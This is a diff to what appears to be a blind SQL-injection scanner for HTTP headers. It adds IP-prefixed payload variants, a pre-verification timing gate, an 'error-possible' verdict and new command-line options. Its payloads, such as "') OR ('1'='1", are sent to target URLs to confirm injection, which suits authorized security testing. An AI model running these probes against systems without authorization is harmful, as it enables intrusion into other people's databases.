@@ -113,6 +113,41 @@ BOOLEAN_PAIRS = [
     ("') OR ('1'='1", "') OR ('1'='2", "paren-or"),
     ("1 OR 1=1", "1 OR 1=2", "numeric-1"),
 ]
+IP_HEADERS = {"X-Forwarded-For", "X-Client-IP", "X-Real-IP"}
+IP_PREFIX = "1.2.3.4"
+
+
+def ip_prefixed(value):
+    return IP_PREFIX + value
+
+
+def time_variants(header, dbms):
+    base_false = DBMS_FALSE[dbms]
+    base = [(t, base_false, "standard") for t in DBMS_TIME[dbms]]
+    if header in IP_HEADERS:
+        ip = [(ip_prefixed(t), ip_prefixed(base_false), "ip-prefixed")
+              for t in DBMS_TIME[dbms]]
+        return ip + base
+    return base
+
+
+def error_payloads_for(header):
+    base = list(ERROR_PAYLOADS)
+    if header in IP_HEADERS:
+        return [ip_prefixed(p) for p in base] + base
+    return base
+
+
+def boolean_pairs_for(header):
+    base = list(BOOLEAN_PAIRS)
+    if header in IP_HEADERS:
+        ip = [(ip_prefixed(t), ip_prefixed(f), "ip-" + tag)
+              for t, f, tag in BOOLEAN_PAIRS
+              if tag in ("single-quote-or", "double-quote-or", "paren-or")]
+        return ip + base
+    return base
+
+
 SQL_ERROR_RE = re.compile(
     r"(SQL syntax|mysql_|MariaDB|ORA-\d{4,5}|PostgreSQL|pg_query|SQLite|"
     r"unclosed quotation|ODBC|OLE DB|SQLSTATE|JDBC|Hibernate|Sequelize|"
@@ -219,6 +254,8 @@ def build_config_hash(args, static_headers):
         "follow_redirects": bool(getattr(args, "follow_redirects", False)),
         "timeout": getattr(args, "timeout", 10.0),
         "verify_rounds": getattr(args, "verify_rounds", 5),
+        "candidate_samples": getattr(args, "candidate_samples", 2),
+        "candidate_baseline_samples": getattr(args, "candidate_baseline_samples", 1),
         "boolean_rounds": getattr(args, "boolean_rounds", 3),
         "candidate_delta": getattr(args, "candidate_delta", 3.5),
         "candidate_min": getattr(args, "candidate_min", 4.5),
@@ -380,12 +417,57 @@ def time_candidate(baseline, attack, args):
     )
 
 
-def verify_time(url, method, header, dbms, encoder, static_headers, template, args, _second=False):
+def candidate_gate(url, method, header, encoder, template, baseline, initial_attack,
+                   static_headers, args):
+    """Cheap two-stage gate before the 25-probe verification storm."""
+    extra_attacks = max(0, getattr(args, "candidate_samples", 2))
+    extra_bases = max(0, getattr(args, "candidate_baseline_samples", 1))
+    if extra_attacks == 0 and extra_bases == 0:
+        return "pass", None
+    benign = encode_value(BASE_HEADERS[header], encoder)
+    attack_value = encode_value(template.format(s=6), encoder)
+    bases = [baseline.get("elapsed")]
+    attacks = [initial_attack.get("elapsed")]
+    samples = []
+    for _ in range(extra_bases):
+        r = probe(url, method, header, benign, static_headers, args)
+        st = classify_result(r, args)
+        samples.append({"kind": "baseline", "status": r.get("status"),
+                        "elapsed": r.get("elapsed"), "state": st})
+        if not r.get("ok") or st != "ok":
+            return "blocked", {"state": st, "samples": samples,
+                               "baseline": bases, "attack": attacks}
+        bases.append(r.get("elapsed"))
+    for _ in range(extra_attacks):
+        r = probe(url, method, header, attack_value, static_headers, args)
+        st = classify_result(r, args)
+        samples.append({"kind": "attack", "status": r.get("status"),
+                        "elapsed": r.get("elapsed"), "state": st})
+        if not r.get("ok") or st != "ok":
+            return "blocked", {"state": st, "samples": samples,
+                               "baseline": bases, "attack": attacks}
+        attacks.append(r.get("elapsed"))
+    baseline_med = median(bases)
+    attack_med = median(attacks)
+    ok = (baseline_med is not None and attack_med is not None
+          and attack_med - baseline_med >= args.candidate_delta
+          and attack_med >= args.candidate_min)
+    return ("pass" if ok else "fail"), {
+        "state": "ok",
+        "baseline": bases,
+        "attack": attacks,
+        "medians": {"baseline": baseline_med, "attack": attack_med},
+        "samples": samples,
+    }
+
+
+def verify_time(url, method, header, dbms, encoder, static_headers, template, args,
+                _second=False, false_template=None, alt_pair=None):
     names = ("baseline", "true6", "false6", "true3", "zero")
     series = {name: [] for name in names}
     meta_series = {name: [] for name in names}
     probe_states = []
-    false_template = DBMS_FALSE[dbms]
+    false_template = false_template if false_template is not None else DBMS_FALSE[dbms]
     for _ in range(max(1, args.verify_rounds)):
         benign = encode_value(BASE_HEADERS[header], encoder)
         probes = [
@@ -505,12 +587,13 @@ def verify_time(url, method, header, dbms, encoder, static_headers, template, ar
 
     if (getattr(args, "require_second_template", True)
             and not _second and not args.all_payloads):
-        alternates = [t for t in DBMS_TIME[dbms] if t != template]
-        if alternates:
-            alt = alternates[0]
+        if alt_pair:
+            alt, alt_false = alt_pair
             v2, m2 = verify_time(url, method, header, dbms, encoder,
-                                 static_headers, alt, args, _second=True)
+                                 static_headers, alt, args, _second=True,
+                                 false_template=alt_false)
             meta["second_template"] = alt
+            meta["second_false_template"] = alt_false
             meta["second_verification"] = m2
             if v2 != "confirmed":
                 meta["second_verdict"] = v2
@@ -529,9 +612,12 @@ def error_hit(result):
     return bool(SQL_ERROR_RE.search(text) or SQL_ERROR_RE.search(hdrs))
 
 
-def verify_error(url, method, header, encoder, static_headers, baseline, args):
-    payloads = (ERROR_PAYLOADS if getattr(args, "all_error_payloads", False)
-                else ERROR_PAYLOADS[:3])
+def verify_error(url, method, header, encoder, static_headers, baseline, args,
+                 payloads=None, control_value=None):
+    if payloads is None:
+        payloads = (ERROR_PAYLOADS if getattr(args, "all_error_payloads", False)
+                    else ERROR_PAYLOADS[:3])
+    control_value = control_value or "nvn"
     hits = 0
     samples = []
     probes_ok = 0
@@ -557,7 +643,7 @@ def verify_error(url, method, header, encoder, static_headers, baseline, args):
             continue
         hits += 1
         if not control_checked:
-            control = probe(url, method, header, encode_value("nvn", encoder),
+            control = probe(url, method, header, encode_value(control_value, encoder),
                             static_headers, args, capture=True)
             control_state = classify_result(control, args)
             control_hit = control_state == "ok" and error_hit(control)
@@ -591,6 +677,19 @@ def verify_error(url, method, header, encoder, static_headers, baseline, args):
             "state": "ok",
             "control_hit": control_hit,
             "control_state": control_state,
+            "hits": hits,
+            "payloads_tested": len(payloads),
+            "probes_ok": probes_ok,
+            "probes_blocked": probes_blocked,
+            "states": sorted(set(blocked_states)),
+            "samples": samples,
+        }
+    if (hits == 1 and control_checked and control_state == "ok"
+            and not control_hit):
+        return "error-possible", {
+            "state": "ok",
+            "control_hit": False,
+            "control_state": "ok",
             "hits": hits,
             "payloads_tested": len(payloads),
             "probes_ok": probes_ok,
@@ -650,7 +749,7 @@ def _same_response(a, b, args):
     return False
 
 
-def verify_boolean(url, method, header, encoder, static_headers, args):
+def verify_boolean(url, method, header, encoder, static_headers, args, pairs=None):
     """Simple boolean-based blind check: true vs false payload pairs.
 
     Requires a stable baseline, a consistent true/false difference, and one
@@ -658,6 +757,7 @@ def verify_boolean(url, method, header, encoder, static_headers, args):
     returns 'boolean-probable' for --leads.
     """
     rounds = max(1, getattr(args, "boolean_rounds", 3))
+    pairs = pairs if pairs is not None else BOOLEAN_PAIRS
     benign = encode_value(BASE_HEADERS[header], encoder)
 
     def brief(items):
@@ -668,7 +768,7 @@ def verify_boolean(url, method, header, encoder, static_headers, args):
     pairs_tested = 0
     pairs_blocked = 0
     blocked_states = []
-    for true_p, false_p, tag in BOOLEAN_PAIRS:
+    for true_p, false_p, tag in pairs:
         bases, trues, falses = [], [], []
         ok = True
         for _ in range(rounds):
@@ -761,27 +861,53 @@ def scan_combination(url, method, header, dbms, encoder, static_headers, args, r
         })
         return records
     if time_mode:
-        for template in (DBMS_TIME[dbms] if args.all_payloads else [DBMS_TIME[dbms][0]]):
+        variants = time_variants(header, dbms)
+        selected = variants if args.all_payloads else variants[:1]
+        for idx, (template, false_template, variant) in enumerate(selected):
             attack_value = encode_value(template.format(s=6), encoder)
             attack = probe(url, method, header, attack_value, static_headers, args)
             attack_state = classify_result(attack, args)
             verdict = "clean"
             verification = None
             state = "ok"
+            alt_pair = None
+            if (getattr(args, "require_second_template", True)
+                    and not args.all_payloads):
+                alt = next((v for v in variants if v[0] != template), None)
+                if alt:
+                    alt_pair = (alt[0], alt[1])
             if not attack.get("ok") or attack_state != "ok":
                 verdict = "untested"
                 state = attack_state
                 reason = "attack-" + attack_state
             elif time_candidate(baseline, attack, args):
-                verdict, verification = verify_time(url, method, header, dbms, encoder,
-                                                    static_headers, template, args)
-                state = (verification or {}).get("state", "ok")
-                reason = verdict
+                gate_status, gate_meta = candidate_gate(
+                    url, method, header, encoder, template, baseline, attack,
+                    static_headers, args)
+                if gate_status == "blocked":
+                    verdict = "untested"
+                    state = gate_meta.get("state", "network-error")
+                    reason = "candidate-gate-" + state
+                    verification = gate_meta
+                elif gate_status == "fail":
+                    verdict = "candidate-false-positive"
+                    state = "ok"
+                    reason = "candidate-gate"
+                    verification = gate_meta
+                else:
+                    verdict, verification = verify_time(
+                        url, method, header, dbms, encoder, static_headers, template,
+                        args, false_template=false_template, alt_pair=alt_pair)
+                    state = (verification or {}).get("state", "ok")
+                    reason = verdict
+                    if isinstance(verification, dict) and gate_meta:
+                        verification["candidate_gate"] = gate_meta
             else:
                 reason = "no-candidate"
             records.append({
                 "mode": "time", "url": url, "method": method, "header": header,
                 "dbms": dbms, "encoder": encoder, "payload": attack_value,
+                "variant": variant,
                 "baseline": record_result(baseline, args),
                 "attack": record_result(attack, args),
                 "coverage": ("all" if args.all_payloads else "first"),
@@ -800,8 +926,13 @@ def scan_combination(url, method, header, dbms, encoder, static_headers, args, r
                     r["reason"] = "single-template-dynamic"
                     r["verification"]["cross_template"] = len(time_confirmed)
     if error_mode:
+        err_all = error_payloads_for(header)
+        err_selected = err_all if getattr(args, "all_error_payloads", False) else err_all[:3]
+        err_control = ip_prefixed("nvn") if header in IP_HEADERS else "nvn"
         verdict, verification = verify_error(url, method, header, encoder,
-                                             static_headers, baseline, args)
+                                             static_headers, baseline, args,
+                                             payloads=err_selected,
+                                             control_value=err_control)
         err_state = (verification or {}).get("state", "ok")
         records.append({
             "mode": "error", "url": url, "method": method, "header": header,
@@ -814,7 +945,8 @@ def scan_combination(url, method, header, dbms, encoder, static_headers, args, r
         })
     if boolean_mode:
         verdict, verification = verify_boolean(url, method, header, encoder,
-                                               static_headers, args)
+                                               static_headers, args,
+                                               pairs=boolean_pairs_for(header))
         payload = verification.get("true_payload") if isinstance(verification, dict) else None
         bool_state = (verification or {}).get("state", "ok")
         records.append({
@@ -1000,19 +1132,19 @@ def save_boolean_evidence(rec, static_headers, args):
 def estimate_base_requests(jobs, args):
     """Guaranteed/base requests per job (verification is extra)."""
     total = 0
-    for (_u, _m, _h, dbms, _e) in jobs:
+    for (_u, _m, header, dbms, _e) in jobs:
         has_mode = False
         n = 0
         if args.time_based:
             has_mode = True
-            n += len(DBMS_TIME[dbms]) if args.all_payloads else 1
+            n += len(time_variants(header, dbms)) if args.all_payloads else 1
         if args.error_based and dbms == args.primary_dbms:
             has_mode = True
-            n += len(ERROR_PAYLOADS) if getattr(args, "all_error_payloads", False) else 3
+            n += len(error_payloads_for(header)) if getattr(args, "all_error_payloads", False) else 3
             n += 1  # control (worst case)
         if getattr(args, "boolean_based", False) and dbms == args.primary_dbms:
             has_mode = True
-            n += max(1, getattr(args, "boolean_rounds", 3)) * 3 * len(BOOLEAN_PAIRS)
+            n += max(1, getattr(args, "boolean_rounds", 3)) * 3 * len(boolean_pairs_for(header))
         if has_mode:
             n += 1  # shared baseline
             total += n
@@ -1038,7 +1170,7 @@ def persist_records(recs, args):
         if args.leads:
             with open(args.leads, "a", encoding="utf-8") as fh:
                 for rec in recs:
-                    if rec["verdict"] in ("error-probable", "boolean-probable"):
+                    if rec["verdict"] in ("error-probable", "error-possible", "boolean-probable"):
                         fh.write("%s | %s | %s | %s | %s | %s | %s\n" % (
                             rec["url"], rec["method"], rec["header"], rec["dbms"],
                             rec["encoder"], rec["verdict"],
@@ -1129,6 +1261,10 @@ def main():
     p.add_argument("--jitter", type=float, default=0.1)
     p.add_argument("--timeout", type=float, default=10.0)
     p.add_argument("--verify-rounds", type=int, default=5)
+    p.add_argument("--candidate-samples", type=int, default=2,
+                   help="extra attack samples before full verification")
+    p.add_argument("--candidate-baseline-samples", type=int, default=1,
+                   help="extra baseline samples before full verification")
     p.add_argument("--candidate-delta", type=float, default=3.5)
     p.add_argument("--candidate-min", type=float, default=4.5)
     p.add_argument("--confirm-delta", type=float, default=3.5)
@@ -1263,6 +1399,11 @@ def main():
             if getattr(args, "require_second_template", True) and not args.all_payloads:
                 per_candidate *= 2
             print("verification adds up to %d requests per time candidate" % per_candidate)
+            gate_attacks = max(0, getattr(args, "candidate_samples", 2))
+            gate_bases = max(0, getattr(args, "candidate_baseline_samples", 1))
+            if gate_attacks or gate_bases:
+                print("candidate gate adds %d attack + %d baseline per candidate"
+                      % (gate_attacks, gate_bases))
         return 0
     if args.max_jobs and planned > args.max_jobs and not args.force:
         p.error("planned requests %d exceed --max-jobs %d; narrow paths/methods/headers or pass --force"
@@ -1350,14 +1491,15 @@ def main():
 
     confirmed = [r for r in all_results if r.get("verdict") == "confirmed"]
     errors = [r for r in all_results if r.get("verdict") == "error-probable"]
+    possibles = [r for r in all_results if r.get("verdict") == "error-possible"]
     booleans = [r for r in all_results if r.get("verdict") == "boolean-probable"]
     untested = [r for r in all_results if r.get("verdict") == "untested"]
     unverified = [r for r in all_results
                   if str(r.get("verdict", "")).startswith("unverified")]
-    log("Done. attempts=%d confirmed=%d error-probable=%d boolean-probable=%d "
-        "untested=%d unverified=%d out=%s"
-        % (len(all_results), len(confirmed), len(errors), len(booleans),
-           len(untested), len(unverified), args.out))
+    log("Done. attempts=%d confirmed=%d error-probable=%d error-possible=%d "
+        "boolean-probable=%d untested=%d unverified=%d out=%s"
+        % (len(all_results), len(confirmed), len(errors), len(possibles),
+           len(booleans), len(untested), len(unverified), args.out))
     return 0
 
 
